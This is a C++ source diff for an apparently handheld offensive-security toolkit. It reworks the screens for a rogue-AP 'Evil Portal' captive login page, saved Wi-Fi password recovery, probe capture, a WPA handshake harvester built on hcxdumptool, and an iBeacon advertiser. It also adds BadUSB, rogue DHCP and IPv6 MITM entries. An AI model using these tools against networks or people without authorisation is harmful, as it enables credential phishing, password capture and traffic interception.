 Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiEvilPortal;
+    if (Screen miss = offer_if_missing(vm, assets, "Evil Portal", {"hostapd", "dnsmasq", "python3"}))
+        return miss;
+    const std::string portals_dir = ensure_subdir("portals");
+    // Shell-safe filename: safe_file_name + a strict charset (the name is embedded in the
+    // launch script and served as the captive page).
+    auto name_safe = [](const std::string& n) {
+        if (!safe_file_name(n)) return false;
+        for (unsigned char c : n)
+            if (!(std::isalnum(c) || c == '.' || c == '_' || c == '-')) return false;
+        return true;
+    };
+
     if (st.name == "run") {
-        const std::string ssid = trim(st.arg);
+        // arg = "<frontend-file>\n<ssid>"  (frontend empty => built-in page)
+        const std::string& a = st.arg;
+        const auto nl = a.find('\n');
+        const std::string frontend = (nl == std::string::npos) ? std::string() : a.substr(0, nl);
+        const std::string ssid = trim((nl == std::string::npos) ? a : a.substr(nl + 1));
         if (ssid.empty()) return make_info(vm, assets, "Evil Portal", "Enter an SSID for the rogue AP.");
         if (ssid.size() > 32) return make_info(vm, assets, "Evil Portal", "SSID must be 32 characters or fewer.");
         for (char c : ssid) {
@@ -6837,12 +7070,9 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
                             c == ' ' || c == '-' || c == '_' || c == '.';
             if (!ok) return make_info(vm, assets, "Evil Portal", "SSID: letters, digits, space, - _ . only.");
         }
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
-        for (const char* dep : {"hostapd", "dnsmasq", "python3"})
-            if (which_bin(dep).empty())
-                return make_info(vm, assets, "Evil Portal",
-                                 std::string(dep) + " is not installed.\n\nEvil Portal needs hostapd, "
-                                 "dnsmasq and python3, plus an AP-capable Wi-Fi adapter.");
+        if (!frontend.empty() && !name_safe(frontend))
+            return make_info(vm, assets, "Evil Portal", "Frontend file name has unsupported characters.");
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string iface;
         if (monitor_adapter_selected()) {
             iface = platform::load_monitor_iface();
@@ -6854,18 +7084,42 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
             return make_info(vm, assets, "Evil Portal",
                              "No Wi-Fi interface available. Select an AP-capable adapter in "
                              "WiFi -> Monitor adapter.");
+        const std::string frontend_path = frontend.empty() ? std::string() : (portals_dir + "/" + frontend);
         return make_run(vm, assets, "Evil Portal",
                         root_stream_worker("AP '" + ssid + "' on " + iface,
-                                           {"/bin/bash", "-c", build_evil_portal_script(iface, ssid)}), tool_help(id));
+                                           {"/bin/bash", "-c",
+                                            build_evil_portal_script(iface, ssid, frontend_path)}),
+                        tool_help(id));
     }
-    return ask_then(vm, assets, id, "Evil Portal", "rogue AP SSID", "", "run");
+
+    if (st.name == "ssid") {
+        const std::string frontend = st.arg;  // carried frontend file ("" = built-in)
+        return make_prompt(vm, assets, "Evil Portal", "rogue AP SSID", "",
+                           [&vm, id, frontend](const std::string& ssid) {
+                               nav(vm, id, "run", frontend + "\n" + trim(ssid));
+                           });
+    }
+
+    // Initial: pick the portal frontend from the portals/ folder (drop .html files there),
+    // or use the built-in login page.
+    std::vector<MenuEntry> e;
+    e.push_back(stage_entry(vm, id, "Built-in login page", "ssid", ""));
+    std::error_code ec;
+    for (const auto& de : fs::directory_iterator(portals_dir, ec)) {
+        std::error_code ec2;
+        if (!de.is_regular_file(ec2)) continue;
+        const std::string n = de.path().filename().string();
+        if (name_safe(n)) e.push_back(stage_entry(vm, id, n, "ssid", n));
+    }
+    e.push_back({"(drop .html in " + portals_dir + ")", [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, "Portal frontend", std::move(e));
 }
 
 // WiFi Pass Recovery: list this device's saved Wi-Fi networks and their PSKs
 // (NetworkManager). Reads local stored secrets; needs root.
 Screen make_pass_recovery(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiPassRecovery;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     std::string cmd;
     if (!which_bin("nmcli").empty()) {
         cmd = "nmcli -t -f NAME,TYPE connection show | awk -F: '$2 ~ /wireless/ {print $1}' | "
@@ -6882,58 +7136,23 @@ Screen make_pass_recovery(VM& vm, AssetManager& assets, const Stage& st) {
                     root_stream_worker("reading saved networks", {"/bin/bash", "-c", cmd}), tool_help(id));
 }
 
-// Probes: passive capture of 802.11 probe requests (devices searching for SSIDs)
-// on the monitor adapter. Read-only; monitor-gated.
+// Probes: hold monitor mode, then tcpdump probe-requests on the capture iface.
 Screen make_wifi_probes(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiProbes;
     if (!monitor_adapter_selected())
         return make_info(vm, assets, "Probes",
                          "Select a USB monitor adapter first (WiFi -> Monitor adapter). Probe-request "
                          "capture needs monitor mode.");
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen miss = offer_if_missing(vm, assets, "Probes", {"tcpdump"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
+    if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
     const std::string bin = which_bin("tcpdump");
-    if (bin.empty()) return make_info(vm, assets, "Probes", "tcpdump is not installed.");
     const std::string mon = platform::load_monitor_iface();
     return make_run(vm, assets, "Probes",
-                    root_stream_worker("probe requests on " + mon,
-                                       {bin, "-l", "-e", "-n", "-i", mon, "type", "mgt", "subtype",
-                                        "probe-req"}), tool_help(id));
-}
-
-// Kvxgotchi: pwnagotchi-style passive WPA harvester on the monitor adapter. Same
-// hcxdumptool backend as Handshake/PMKID, but with a live ASCII-face status line and
-// a running capture count for a friendlier UI. ASCII only (device font has no emoji).
-Worker kvxgotchi_worker(std::string mon) {
-    return [mon](Cancel& cancel, const Log& log, const Status& status) {
-        status("(o_o) booting...");
-        const std::string cmd = "mkdir -p /tmp/kvxputerzero-captures; exec hcxdumptool -i " + mon +
-                                " -w /tmp/kvxputerzero-captures/gotchi-$(date +%Y%m%d-%H%M%S).pcapng "
-                                "--enable_status=3";
-        int caught = 0;
-        std::string err;
-        const bool ok = platform::run_root_stream(
-            {"/bin/bash", "-c", cmd}, [&cancel]() { return cancel.load(); },
-            [&](const std::string& line) {
-                const std::string l = printable(line);
-                const bool hit = l.find("PMKID") != std::string::npos || l.find("M1M2") != std::string::npos ||
-                                 l.find("EAPOL") != std::string::npos || l.find("AUTHENTICATION") != std::string::npos;
-                if (hit) {
-                    ++caught;
-                    log("GOT! " + l);
-                } else {
-                    log(l);
-                }
-                const char* face = caught == 0 ? "(o_o)" : (caught < 3 ? "(^_^)" : "(^o^)/");
-                status(sfmt("%s  %d caught  [%s]", face, caught, mon.c_str()));
-            },
-            err);
-        if (!ok) {
-            log(err.empty() ? "could not start" : err);
-            status("(x_x) error");
-            return;
-        }
-        status(sfmt("(-_-)zzz  stopped - %d caught", caught));
-    };
+                    monitor_tcpdump_worker("probe requests", mon,
+                                           {bin, "-l", "-e", "-n", "-i", mon, "type", "mgt", "subtype",
+                                            "probe-req"}),
+                    tool_help(id));
 }
 
 Screen make_kvxgotchi(VM& vm, AssetManager& assets, const Stage& st) {
@@ -6942,12 +7161,9 @@ Screen make_kvxgotchi(VM& vm, AssetManager& assets, const Stage& st) {
         return make_info(vm, assets, "Kvxgotchi",
                          "Select a USB monitor adapter first (WiFi -> Monitor adapter). Passive WPA "
                          "harvesting needs monitor mode.");
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
-    if (which_bin("hcxdumptool").empty())
-        return make_info(vm, assets, "Kvxgotchi",
-                         "hcxdumptool is not installed.\n\nInstall it to passively harvest WPA "
-                         "handshakes/PMKIDs (hashcat 22000). No deauth flooding.");
-    return make_run(vm, assets, "Kvxgotchi", kvxgotchi_worker(platform::load_monitor_iface()), tool_help(id));
+    if (Screen miss = offer_if_missing(vm, assets, "Kvxgotchi", {"hcxdumptool"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
+    return std::make_unique<screen::KvxgotchiScreen>(vm, assets, platform::load_monitor_iface());
 }
 
 // iBeacon: advertise an Apple iBeacon frame via BlueZ mgmt (btmgmt). The advertising
@@ -6975,16 +7191,41 @@ Worker ibeacon_worker(std::string advhex, std::string label) {
 
 Screen make_ibeacon(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::BleIBeacon;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
-    if (which_bin("btmgmt").empty())
-        return make_info(vm, assets, "iBeacon",
-                         "btmgmt (bluez) is not installed.\n\nIt is needed to register the BLE "
-                         "advertisement.");
-    // Flags AD (020106) + Apple manufacturer iBeacon prefix + sample UUID + major/minor/tx.
-    const std::string uuid = "e2c56db5dffb48d2b060d0f5a71096e0";  // well-known sample
-    const std::string advhex = "020106" "1aff4c000215" + uuid + "0000" "0000" "c5";
-    return make_run(vm, assets, "iBeacon",
-                    ibeacon_worker(advhex, "UUID " + uuid + " major 0 minor 0"), tool_help(id));
+    if (Screen miss = offer_if_missing(vm, assets, "iBeacon", {"btmgmt"})) return miss;
+    if (st.name == "run") {
+        // Parse "uuid [major] [minor]"; uuid = 32 hex, major/minor default 0 (0..65535).
+        std::vector<std::string> tok;
+        std::string cur;
+        for (char c : trim(st.arg)) {
+            if (c == ' ') { if (!cur.empty()) { tok.push_back(cur); cur.clear(); } }
+            else cur.push_back(c);
+        }
+        if (!cur.empty()) tok.push_back(cur);
+        std::string uuid = tok.empty() ? std::string() : tok[0];
+        bool uuid_ok = uuid.size() == 32;
+        for (char c : uuid)
+            if (!std::isxdigit(static_cast<unsigned char>(c))) uuid_ok = false;
+        if (!uuid_ok)
+            return make_info(vm, assets, "iBeacon",
+                             "Enter a 32-hex UUID, then optional major minor.\n\n"
+                             "e.g. e2c56db5dffb48d2b060d0f5a71096e0 0 0");
+        const long major = tok.size() > 1 ? std::strtol(tok[1].c_str(), nullptr, 10) : 0;
+        const long minor = tok.size() > 2 ? std::strtol(tok[2].c_str(), nullptr, 10) : 0;
+        if (major < 0 || major > 65535 || minor < 0 || minor > 65535)
+            return make_info(vm, assets, "iBeacon", "major and minor must be 0..65535.");
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
+        if (Screen need = require_ble_radio(vm, assets, id, "run:" + st.arg); need) return need;
+        char mm[5], nn[5];
+        std::snprintf(mm, sizeof(mm), "%04lx", major);
+        std::snprintf(nn, sizeof(nn), "%04lx", minor);
+        // Flags AD (020106) + Apple manufacturer iBeacon prefix + UUID + major/minor/tx(c5).
+        const std::string advhex = "020106" "1aff4c000215" + uuid + mm + nn + "c5";
+        return make_run(vm, assets, "iBeacon",
+                        ibeacon_worker(advhex, sfmt("UUID %s major %ld minor %ld", uuid.c_str(), major, minor)),
+                        tool_help(id));
+    }
+    return ask_then(vm, assets, id, "iBeacon", "uuid [major] [minor]",
+                    "e2c56db5dffb48d2b060d0f5a71096e0 0 0", "run");
 }
 
 Screen make_sip_options(VM& vm, AssetManager& assets, const Stage& st) {
@@ -7427,6 +7668,12 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
         return make_run(vm, assets, "WiFi Dead Drop", http_share_worker(ensure_subdir("dead-drop"), true, "Dead Drop"));
     case ToolId::Roku: return make_roku(vm, assets, st);
     case ToolId::HidRemote: return std::make_unique<screen::HidRemoteScreen>(vm, assets);
+    case ToolId::UsbBadUsb:
+        return std::make_unique<screen::HidRemoteScreen>(vm, assets,
+                                                         screen::HidRemoteScreen::Seed::BadUsbUsb);
+    case ToolId::BleBadBle:
+        return std::make_unique<screen::HidRemoteScreen>(vm, assets,
+                                                         screen::HidRemoteScreen::Seed::BadUsbBle);
     case ToolId::UsbMassStorage: return std::make_unique<screen::MassStorageScreen>(vm, assets);
     case ToolId::WireGuard: return make_wireguard(vm, assets, st);
     case ToolId::Printer: return make_printer(vm, assets, st);
@@ -7447,6 +7694,8 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::NetSsdpPoison: return make_ssdp_poison(vm, assets, st);
     case ToolId::NetSmbEnum: return make_smb_enum(vm, assets, st);
     case ToolId::NetSwitchDns: return make_switch_dns(vm, assets, st);
+    case ToolId::NetRogueDhcp: return make_rogue_dhcp(vm, assets, st);
+    case ToolId::NetIpv6RaMitm: return make_ipv6_ra_mitm(vm, assets, st);
     case ToolId::NetArpMitm: return make_arp_mitm(vm, assets, st);
     case ToolId::NetReverseTunnel: return make_reverse_tunnel(vm, assets, st);
     case ToolId::WifiChangeMac: return make_change_mac(vm, assets, st);
@@ -7457,40 +7706,38 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::WifiProbes: return make_wifi_probes(vm, assets, st);
     case ToolId::WifiKvxgotchi: return make_kvxgotchi(vm, assets, st);
     case ToolId::BleIBeacon: return make_ibeacon(vm, assets, st);
+    case ToolId::InstallTools: return make_install_tools(vm, assets, st);
 
     // --- BLE -----------------------------------------------------------------------------
     case ToolId::BleScan:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::Scan, "BLE Scan", "ble-scan");
+        return make_ble_wall(vm, assets, id, param, BleMode::Scan, "BLE Scan", "ble-scan");
     case ToolId::BleHunter:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
         // Unified device list (same table as Scan / Wall / Recon): names or MAC,
         // type badge, OUI vendor in the detail, sorted by signal (closest first).
-        return make_ble_wall(vm, assets, BleMode::Hunter, "BLE Hunter", "ble-hunter");
+        return make_ble_wall(vm, assets, id, param, BleMode::Hunter, "BLE Hunter", "ble-hunter");
     case ToolId::BleSniffer:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::Sniffer, "BLE Sniffer", "ble-sniffer");
+        return make_ble_wall(vm, assets, id, param, BleMode::Sniffer, "BLE Sniffer", "ble-sniffer");
     case ToolId::WallOfFlipper:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::Flipper, "Wall Of Flipper", "ble-flipper");
+        return make_ble_wall(vm, assets, id, param, BleMode::Flipper, "Wall Of Flipper", "ble-flipper");
     case ToolId::WallOfAirtag:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::Airtag, "Wall Of Airtag", "ble-airtag");
+        return make_ble_wall(vm, assets, id, param, BleMode::Airtag, "Wall Of Airtag", "ble-airtag");
     case ToolId::SkimmerDetector:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::Skimmer, "Skimmer Detector", "ble-skimmer");
+        return make_ble_wall(vm, assets, id, param, BleMode::Skimmer, "Skimmer Detector", "ble-skimmer");
     case ToolId::DroneId:
-        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
-        return make_ble_wall(vm, assets, BleMode::DroneId, "Drone ID (BLE)", "ble-drone");
+        return make_ble_wall(vm, assets, id, param, BleMode::DroneId, "Drone ID (BLE)", "ble-drone");
     case ToolId::BleDisconnect: return make_ble_disconnect(vm, assets);
     case ToolId::NinebotStatus:
+        if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
         return make_info_card(vm, assets, "Ninebot Status",
                               ble_status_info_worker("ninebot", "6e400001-b5a3-f393-e0a9-e50e24dcca9e"));
     case ToolId::AmiiboStatus:
+        if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
         return make_info_card(vm, assets, "Amiibolink Status", ble_status_info_worker("amiibo", ""));
     case ToolId::Pn532Status:
+        if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
         return make_info_card(vm, assets, "PN532-BLE Status", ble_status_info_worker("pn532", ""));
     case ToolId::ChameleonStatus:
+        if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
         return make_info_card(vm, assets, "Chameleon Status", ble_status_info_worker("chameleon", ""));
 
     // --- Tools leftovers -----------------------------------------------------------------
